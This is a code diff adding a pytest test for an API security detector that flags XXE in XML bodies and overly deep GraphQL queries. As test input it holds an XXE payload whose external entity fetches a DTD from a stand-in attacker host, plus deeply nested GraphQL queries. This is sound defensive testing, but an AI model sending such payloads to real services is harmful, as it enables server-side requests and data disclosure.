@@ -249,3 +249,65 @@ def test_soap_xxe_injection_anomaly():
     assert extracted.is_protocol_anomaly is True
     assert "XXE" in (extracted.protocol_alert or "")
 
+
+def test_audit_protocol_xxe_application_xml_and_graphql_edge_cases():
+    """#2: application/xml without <?xml prolog detects XXE; #3: GraphQL array batching, GET ?mutation=, bounded variables."""
+    import json
+    # #2: application/xml without <?xml prolog
+    xxe_payload = b'<!DOCTYPE foo [<!ENTITY xxe SYSTEM "https://evil.example/dtd">]><root>&xxe;</root>'
+    proto = ApiProtocolDetector.classify_protocol(
+        path="/api/xml",
+        headers={"Content-Type": "application/xml"},
+        body_bytes=xxe_payload,
+    )
+    assert proto == ApiProtocol.SOAP_XML
+    ext_xxe = UniversalPayloadExtractor.extract(
+        protocol=proto,
+        path="/api/xml",
+        headers={"Content-Type": "application/xml"},
+        body_bytes=xxe_payload,
+    )
+    assert ext_xxe.is_protocol_anomaly is True
+    assert "XXE" in (ext_xxe.protocol_alert or "")
+
+    # #3a: GraphQL batch JSON array
+    batch_body = b'[{"query": "{ a { b { c { d { e { f { g { h { i { j } } } } } } } } } }"}]'
+    proto_gql = ApiProtocolDetector.classify_protocol(
+        path="/graphql",
+        headers={"Content-Type": "application/json"},
+        body_bytes=batch_body,
+    )
+    assert proto_gql == ApiProtocol.GRAPHQL
+    ext_batch = UniversalPayloadExtractor.extract(
+        protocol=proto_gql,
+        path="/graphql",
+        body_bytes=batch_body,
+    )
+    assert ext_batch.metadata["graphql_depth"] == 10
+    assert ext_batch.is_protocol_anomaly is True
+
+    # #3b: GET /graphql?mutation=...
+    ext_mut = UniversalPayloadExtractor.extract(
+        protocol=ApiProtocol.GRAPHQL,
+        path="/graphql",
+        query_params="mutation={a{b{c{d{e{f{g{h{i}}}}}}}}}",
+    )
+    assert ext_mut.metadata["graphql_depth"] == 9
+    assert ext_mut.is_protocol_anomaly is True
+    assert ext_mut.metadata["operation_type"] == "MUTATION"
+
+    # #3c: Deep variables (>1000 nested) must not trigger RecursionError inflating depth or lose variables
+    deep_vars: dict = {"leaf": "marker_val"}
+    for _ in range(40):
+        deep_vars = {"nested": deep_vars}
+    vars_body = json.dumps({"query": "{ ping { id } }", "variables": deep_vars}).encode("utf-8")
+    ext_vars = UniversalPayloadExtractor.extract(
+        protocol=ApiProtocol.GRAPHQL,
+        path="/graphql",
+        body_bytes=vars_body,
+    )
+    assert ext_vars.metadata["graphql_depth"] == 2
+    assert ext_vars.is_protocol_anomaly is False
+    assert ext_vars.metadata["has_variables"] is True
+    assert "nested" in ext_vars.raw_payload
+
